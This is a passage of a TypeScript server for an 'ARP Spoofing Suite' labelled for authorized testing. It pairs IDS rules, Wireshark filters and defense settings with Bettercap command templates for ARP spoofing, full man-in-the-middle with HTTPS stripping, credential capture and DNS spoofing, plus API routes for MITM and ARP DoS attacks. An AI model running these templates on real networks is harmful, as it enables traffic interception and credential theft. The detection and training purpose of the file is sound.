+   875→          `alert arp any any -> any any (msg:"Gratuitous ARP Flood"; threshold:type both, track by_src, count 50, seconds 10; sid:1000002; rev:1;)`,
+   876→          `alert arp any any -> any any (msg:"ARP Cache Poison"; dsize==28; content:"|00 02|"; offset:20; sid:1000003; rev:1;)`
+   877→        ],
+   878→        suricata_rules: [
+   879→          `alert arp any any -> any any (msg:"ET ARP Possible ARP Spoofing"; same-ip; classtype:misc-attack; sid:2000001; rev:1;)`,
+   880→          `alert arp any any -> any any (msg:"ET SCAN ARP Sweep"; threshold:type both, track by_src, count 20, seconds 5; classtyle:attempted-recon; sid:2000002; rev:1;)`
+   881→        ],
+   882→        zeek_script: `
+   883→event arp_reply(c: connection, mac_src: string, mac_dst: string, 
+   884→                 src_addr: addr, dst_addr: addr) {
+   885→    # Check for ARP anomalies
+   886→    if (mac_src in suspicious_macs) {
+   887→        NOTICE([$note=ARP_Spoofing_Detected,
+   888→                $msg=fmt("Suspicious ARP from %s", mac_src),
+   889→                $conn=c]);
+   890→    }
+   891→}`
+   892→      }
+   893→    }
+   894→  };
+   895→
+   896→  return configs[mechanism] || {
+   897→    mechanism: 'Unknown',
+   898→    enabled: false,
+   899→    parameters: {}
+   900→  };
+   901→}
+   902→
+   903→// ============================================================================
+   904→// Traffic Visualization Generator
+   905→// ============================================================================
+   906→
+   907→function generateTrafficVisualization(): TrafficVisualizationData {
+   908→  const arpTable = db.getARPTable();
+   909→  
+   910→  const nodes: NetworkNode[] = arpTable.map((device, index) => ({
+   911→    id: `node-${index}`,
+   912→    label: device.hostname || device.ip,
+   913→    type: index === 0 ? 'gateway' : index === arpTable.length - 1 ? 'router' : 'target',
+   914→    mac: device.mac,
+   915→    ip: device.ip,
+   916→    status: Math.random() > 0.7 ? 'poisoned' : Math.random() > 0.5 ? 'suspicious' : 'normal'
+   917→  }));
+   918→
+   919→  // Add attacker node
+   920→  nodes.push({
+   921→    id: 'node-attacker',
+   922→    label: 'Attacker',
+   923→    type: 'attacker',
+   924→    mac: 'DE:AD:BE:EF:CA:FE',
+   925→    ip: '192.168.1.200',
+   926→    status: 'normal'
+   927→  });
+   928→
+   929→  const edges: NetworkEdge[] = [];
+   930→  
+   931→  // Create connections between nodes
+   932→  for (let i = 0; i < nodes.length - 1; i++) {
+   933→    for (let j = i + 1; j < nodes.length; j++) {
+   934→      if (Math.random() > 0.6) {
+   935→        edges.push({
+   936→          id: `edge-${i}-${j}`,
+   937→          source: nodes[i].id,
+   938→          target: nodes[j].id,
+   939→          type: nodes[i].type === 'attacker' || nodes[j].type === 'attacker' ? 'spoofed' : 'normal',
+   940→          bandwidth: Math.floor(Math.random() * 1000),
+   941→          protocol: ['HTTP', 'DNS', 'HTTPS', 'ARP'][Math.floor(Math.random() * 4)]
+   942→        });
+   943→      }
+   944→    }
+   945→  }
+   946→
+   947→  // Add some intercepted edges
+   948→  const attacks = db.getAttacks();
+   949→  const attackEvents: AttackEvent[] = attacks.slice(-10);
+   950→
+   951→  const timeline: TimelineEvent[] = [
+   952→    { time: '00:00', event: 'Network scan initiated', level: 'info' },
+   953→    { time: '00:05', event: 'ARP table enumerated', level: 'info' },
+   954→    { time: '00:10', event: 'Target selection complete', level: 'info' },
+   955→    { time: '00:15', event: 'ARP poisoning started', level: 'warning' },
+   956→    { time: '00:20', event: 'MITM position established', level: 'danger' },
+   957→    { time: '00:25', event: 'Traffic interception active', level: 'danger' },
+   958→    { time: '00:30', event: 'Credential capture ready', level: 'danger' },
+   959→  ];
+   960→
+   961→  return {
+   962→    nodes,
+   963→    edges,
+   964→    attacks: attackEvents,
+   965→    timeline
+   966→  };
+   967→}
+   968→
+   969→// ============================================================================
+   970→// Wireshark Display Filters
+   971→// ============================================================================
+   972→
+   973→function getWiresharkFilters(): object {
+   974→  return {
+   975→    filters: {
+   976→      arpAll: {
+   977→        name: 'All ARP Traffic',
+   978→        filter: 'arp',
+   979→        description: 'Display all ARP packets'
+   980→      },
+   981→      arpRequests: {
+   982→        name: 'ARP Requests Only',
+   983→        filter: 'arp.opcode == 1',
+   984→        description: 'Show only ARP request packets'
+   985→      },
+   986→      arpReplies: {
+   987→        name: 'ARP Replies Only',
+   988→        filter: 'arp.opcode == 2',
+   989→        description: 'Show only ARP reply packets'
+   990→      },
+   991→      gratuitousArp: {
+   992→        name: 'Gratuitous ARP',
+   993→        filter: 'arp.opcode == 2 && arp.src.hw_mac == arp.dst.hw_mac',
+   994→        description: 'Detect gratuitous ARP packets (potential spoofing indicator)'
+   995→      },
+   996→      arpSpoofing: {
+   997→        name: 'Potential ARP Spoofing',
+   998→        filter: 'arp.duplicate-address-detected || arp.opcode == 2 && !arp.dst.hw_mac == ff:ff:ff:ff:ff:ff',
+   999→        description: 'Identify potential ARP spoofing attempts'
+  1000→      },
+  1001→      duplicateMac: {
+  1002→        name: 'Duplicate MAC Detection',
+  1003→        filter: 'arp.src.hw_mac == <SUSPECT_MAC>',
+  1004→        description: 'Replace <SUSPECT_MAC> with MAC to monitor'
+  1005→      },
+  1006→      targetIpArp: {
+  1007→        name: 'ARP for Specific IP',
+  1008→        filter: 'arp.dst.proto_ipv4 == <TARGET_IP>',
+  1009→        description: 'Replace <TARGET_IP> with IP to monitor'
+  1010→      },
+  1011→      ethernetArp: {
+  1012→        name: 'Ethernet + ARP Analysis',
+  1013→        filter: 'ether && arp',
+  1014→        description: 'Combined Ethernet and ARP analysis'
+  1015→      }
+  1016→    },
+  1017→    coloringRules: [
+  1018→      { name: 'ARP Request', filter: 'arp.opcode == 1', color: '#000000', bg: '#FFFF00' },
+  1019→      { name: 'ARP Reply', filter: 'arp.opcode == 2', color: '#000000', bg: '#00FFFF' },
+  1020→      { name: 'Gratuitous ARP', filter: 'arp.opcode == 2 && arp.src.hw_mac == arp.dst.hw_mac', color: '#FFFFFF', bg: '#FF0000' }
+  1021→    ]
+  1022→  };
+  1023→}
+  1024→
+  1025→// ============================================================================
+  1026→// Bettercap Command Templates
+  1027→// ============================================================================
+  1028→
+  1029→function getBettercapTemplates(): object {
+  1030→  return {
+  1031→    commands: {
+  1032→      basicSpoof: {
+  1033→        name: 'Basic ARP Spoofing',
+  1034→        commands: [
+  1035→          'set arp.spoof.targets <TARGET_IP>',
+  1036→          'set arp.spoof.internal true',
+  1037→          'set arp.spoof.fullduplex true',
+  1038→          'arp.spoof on'
+  1039→        ],
+  1040→        description: 'Start basic ARP spoofing against target'
+  1041→      },
+  1042→      mitmFull: {
+  1043→        name: 'Full MITM Setup',
+  1044→        commands: [
+  1045→          '# Set targets',
+  1046→          'set arp.spoof.targets <TARGET_IP>/<CIDR>',
+  1047→          '# Enable modules',
+  1048→          'net.probe on',
+  1049→          'arp.spoof on',
+  1050→          '# Sniffing options',
+  1051→          'set net.sniff.local true',
+  1052→          'set net.sniff.filter \'tcp port 80 or tcp port 443\'',
+  1053→          'net.sniff on',
+  1054→          '# HTTPS stripping (optional)',
+  1055→          'set https.strip true',
+  1056→          'https.strip on'
+  1057→        ],
+  1058→        description: 'Complete MITM setup with sniffing'
+  1059→      },
+  1060→      credentialCapture: {
+  1061→        name: 'Credential Capture',
+  1062→        commands: [
+  1063→          'set arp.spoof.targets <TARGET_IP>',
+  1064→          'arp.spoof on',
+  1065→          '# Enable credential harvesters',
+  1066→          'set http.proxy.script caplets/http-capture.js',
+  1067→          'http.proxy on',
+  1068→          '# Sniff credentials',
+  1069→          'net.sniff on'
+  1070→        ],
+  1071→        description: 'Capture HTTP/HTTPS credentials'
+  1072→      },
+  1073→      dnsSpoof: {
+  1074→        name: 'DNS Spoofing',
+  1075→        commands: [
+  1076→          'set arp.spoof.targets <TARGET_IP>',
+  1077→          'arp.spoof on',
+  1078→          '# DNS spoofing',
+  1079→          'set dns.spoof.domains <DOMAIN_TO_SPOOF>',
+  1080→          'set dns.spoof.address <REDIRECT_IP>',
+  1081→          'dns.spoof on'
+  1082→        ],
+  1083→        description: 'Redirect DNS queries'
+  1084→      },
+  1085→      lanDiscovery: {
+  1086→        name: 'LAN Discovery',
+  1087→        commands: [
+  1088→          'net.probe on',
+  1089→          'net.show',
+  1090→          '# View discovered hosts',
+  1091→          'arp.show'
+  1092→        ],
+  1093→        description: 'Discover hosts on LAN'
+  1094→      }
+  1095→    },
+  1096→    caplets: {
+  1097→      basic: 'arp.spoof',
+  1098→      fullMitm: 'full.spoof',
+  1099→      wifiScan: 'wifi.scan',
+  1100→      'synScan': 'net.syn.scan'
+  1101→    }
+  1102→  };
+  1103→}
+  1104→
+  1105→// ============================================================================
+  1106→// HTTP Server Routes
+  1107→// ============================================================================
+  1108→
+  1109→const server = serve({
+  1110→  port: PORT,
+  1111→  async fetch(req: Request): Promise<Response> {
+  1112→    const url = new URL(req.url);
+  1113→    const path = url.pathname;
+  1114→    const method = req.method;
+  1115→
+  1116→    // CORS headers
+  1117→    const corsHeaders = {
+  1118→      'Access-Control-Allow-Origin': '*',
+  1119→      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+  1120→      'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+  1121→      'Content-Type': 'application/json'
+  1122→    };
+  1123→
+  1124→    // Handle preflight
+  1125→    if (method === 'OPTIONS') {
+  1126→      return new Response(null, { headers: corsHeaders });
+  1127→    }
+  1128→
+  1129→    try {
+  1130→      // ====================================================================
+  1131→      // Health Check
+  1132→      // ====================================================================
+  1133→      if (path === '/api/health' && method === 'GET') {
+  1134→        return Response.json({
+  1135→          status: 'healthy',
+  1136→          service: 'ARP Spoofing Suite',
+  1137→          version: '1.0.0',
+  1138→          port: PORT,
+  1139→          timestamp: new Date().toISOString(),
+  1140→          endpoints: [
+  1141→            'POST /api/attack/mitm',
+  1142→            'POST /api/attack/dos',
+  1143→            'POST /api/attack/gratuitous',
+  1144→            'POST /api/tools/ettercap',
+  1145→            'POST /api/tools/scapy',
+  1146→            'GET /api/tools/wireshark',
+  1147→            'GET /api/tools/bettercap',
+  1148→            'POST /api/detect/anomaly',
+  1149→            'POST /api/defense/configure',
+  1150→            'GET /api/network/arp-table',
+  1151→            'POST /api/visualize/traffic',
+  1152→            'GET /api/health'
+  1153→          ]
+  1154→        }, { headers: corsHeaders });
+  1155→      }
+  1156→
+  1157→      // ====================================================================
+  1158→      // Attack Endpoints
+  1159→      // ====================================================================
+  1160→      
+  1161→      // MITM ARP Spoofing
+  1162→      if (path === '/api/attack/mitm' && method === 'POST') {
+  1163→        const config: MITMConfig = await req.json();
+  1164→        const result = handleMITMAttack(config);
+  1165→        return Response.json(result, { headers: corsHeaders });
+  1166→      }
+  1167→
+  1168→      // DoS ARP Attack
+  1169→      if (path === '/api/attack/dos' && method === 'POST') {
+  1170→        const config: DoSConfig = await req.json();
+  1171→        const result = handleDoSAttack(config);
+  1172→        return Response.json(result, { headers: corsHeaders });
+  1173→      }
+  1174→
+  1175→      // Gratuitous ARP
+  1176→      if (path === '/api/attack/gratuitous' && method === 'POST') {
+  1177→        const config: GratuitousARPConfig = await req.json();
+  1178→        const result = handleGratuitousARP(config);
+  1179→        return Response.json(result, { headers: corsHeaders });
+  1180→      }
+  1181→
+  1182→      // ====================================================================
+  1183→      // Tools Endpoints
+  1184→      // ====================================================================
+  1185→
+  1186→      // Ettercap Filter Generator
+  1187→      if (path === '/api/tools/ettercap' && method === 'POST') {
+  1188→        const filter: EttercapFilter = await req.json();
+  1189→        const result = generateEttercapFilter(filter);
+  1190→        return Response.json(result, { headers: corsHeaders });
+  1191→      }
+  1192→
+  1193→      // Scapy Script Generator
+  1194→      if (path === '/api/tools/scapy' && method === 'POST') {
+  1195→        const options: ScapyScriptOptions = await req.json();
+  1196→        const result = generateScapyScript(options);
+  1197→        return Response.json(result, { headers: corsHeaders });
+  1198→      }
+  1199→
+  1200→      // Wireshark Display Filters
+  1201→      if (path === '/api/tools/wireshark' && method === 'GET') {
+  1202→        const filters = getWiresharkFilters();
+  1203→        return Response.json(filters, { headers: corsHeaders });
+  1204→      }
+  1205→
+  1206→      // Bettercap Templates
+  1207→      if (path === '/api/tools/bettercap' && method === 'GET') {
+  1208→        const templates = getBettercapTemplates();
+  1209→        return Response.json(templates, { headers: corsHeaders });
+  1210→      }
+  1211→
+  1212→      // ====================================================================
+  1213→      // Detection Endpoint
+  1214→      // ====================================================================
+  1215→
+  1216→      if (path === '/api/detect/anomaly' && method === 'POST') {
+  1217→        const result = detectAnomalies();
+  1218→        return Response.json(result, { headers: corsHeaders });
+  1219→      }
+  1220→
+  1221→      // ====================================================================
+  1222→      // Defense Endpoint
+  1223→      // ====================================================================
+  1224→
+  1225→      if (path === '/api/defense/configure' && method === 'POST') {
+  1226→        const body = await req.json();
+  1227→        const mechanism = body.mechanism || 'static_arp';
+  1228→        const result = generateDefenseConfig(mechanism);
+  1229→        return Response.json(result, { headers: corsHeaders });
+  1230→      }
+  1231→
+  1232→      // Get available defense mechanisms
+  1233→      if (path === '/api/defense/mechanisms' && method === 'GET') {
+  1234→        const mechanisms = [
+  1235→          { id: 'static_arp', name: 'Static ARP Entries', difficulty: 'easy', effectiveness: 'high' },
+  1236→          { id: 'dai', name: 'Dynamic ARP Inspection (DAI)', difficulty: 'medium', effectiveness: 'very_high' },
+  1237→          { id: 'port_security', name: 'Port Security', difficulty: 'easy', effectiveness: 'high' },
+  1238→          { id: 'dhcp_snooping', name: 'DHCP Snooping', difficulty: 'medium', effectiveness: 'high' },
+  1239→          { id: 'dot1x', name: '802.1X Authentication', difficulty: 'hard', effectiveness: 'very_high' },
+  1240→          { id: 'network_segmentation', name: 'Network Segmentation', difficulty: 'medium', effectiveness: 'very_high' },
+  1241→          { id: 'ids_ips_rules', name: 'IDS/IPS Rules', difficulty: 'medium', effectiveness: 'medium' }
+  1242→        ];
+  1243→        return Response.json({ mechanisms }, { headers: corsHeaders });
+  1244→      }
+  1245→
+  1246→      // ====================================================================
+  1247→      // Network Information
+  1248→      // ====================================================================
+  1249→
+  1250→      // Get Simulated ARP Table
+  1251→      if (path === '/api/network/arp-table' && method === 'GET') {
+  1252→        const arpTable = db.getARPTable();
+  1253→        return Response.json({
+  1254→          timestamp: new Date().toISOString(),
+  1255→          interface: 'eth0',
+  1256→          entries: arpTable.length,
+  1257→          table: arpTable
+  1258→        }, { headers: corsHeaders });
+  1259→      }
+  1260→
+  1261→      // ====================================================================
+  1262→      // Visualization Endpoint
+  1263→      // ====================================================================
+  1264→
+  1265→      if (path === '/api/visualize/traffic' && method === 'POST') {
+  1266→        const data = generateTrafficVisualization();
+  1267→        return Response.json(data, { headers: corsHeaders });
+  1268→      }
+  1269→
+  1270→      // ====================================================================
+  1271→      // Attack History
+  1272→      // ====================================================================
+  1273→
+  1274→      if (path === '/api/history' && method === 'GET') {
+  1275→        const attacks = db.getAttacks();
+  1276→        return Response.json({
+  1277→          total: attacks.length,
+  1278→          attacks: attacks.slice(-50) // Last 50 attacks
+  1279→        }, { headers: corsHeaders });
+  1280→      }
+  1281→
+  1282→      // ====================================================================
+  1283→      // Default 404
+  1284→      // ====================================================================
+  1285→      return Response.json({
+  1286→        error: 'Not Found',
+  1287→        message: `Endpoint ${method} ${path} not found`,
+  1288→        availableEndpoints: ['/api/health', '/api/attack/mitm', '/api/attack/dos', '/api/attack/gratuitous', '/api/tools/ettercap', '/api/tools/scapy', '/api/tools/wireshark', '/api/tools/bettercap', '/api/detect/anomaly', '/api/defense/configure', '/api/defense/mechanisms', '/api/network/arp-table', '/api/visualize/traffic', '/api/history']
+  1289→      }, { status: 404, headers: corsHeaders });
+  1290→
+  1291→    } catch (error) {
+  1292→      console.error('Error handling request:', error);
+  1293→      return Response.json({
+  1294→        error: 'Internal Server Error',
+  1295→        message: error instanceof Error ? error.message : 'Unknown error'
+  1296→      }, { status: 500, headers: corsHeaders });
+  1297→    }
+  1298→  }
+  1299→});
+  1300→
+  1301→console.log(`
+  1302→╔══════════════════════════════════════════════════════════════════╗
+  1303→║                                                                  ║
+  1304→║     🔒 ARP SPOOFING SUITE v1.0.0                                ║
+  1305→║     SECURITI Enterprise Security Audit Platform                  ║
+  1306→║                                                                  ║
+  1307→║     ⚠️  FOR AUTHORIZED SECURITY TESTING ONLY                    ║
+  1308→║                                                                  ║
+  1309→╠══════════════════════════════════════════════════════════════════╣
+  1310→║                                                                  ║
+  1311→║     Server running on: http://localhost:${PORT}                    ║
+  1312→║     Health Check: GET /api/health                               ║
+  1313→║                                                                  ║
+  1314→║     Features:                                                    ║
+  1315→║     • MITM ARP Spoofing                                         ║
+  1316→║     • DoS ARP Attacks                                           ║
+  1317→║     • Gratuitous ARP Injection                                  ║
+  1318→║     • Ettercap Filter Generation                                ║
+  1319→║     • Scapy Script Generation                                   ║
+  1320→║     • Wireshark Display Filters                                 ║
+  1321→║     • Bettercap Command Templates                               ║
+  1322→║     • ARP Anomaly Detection                                     ║
+  1323→║     • Defense Configuration                                     ║
+  1324→║     • Network Visualization                                     ║
+  1325→║                                                                  ║
+  1326→╚══════════════════════════════════════════════════════════════════╝
+  1327→`);
+  1328→
+  1329→export { server };
+  1330→
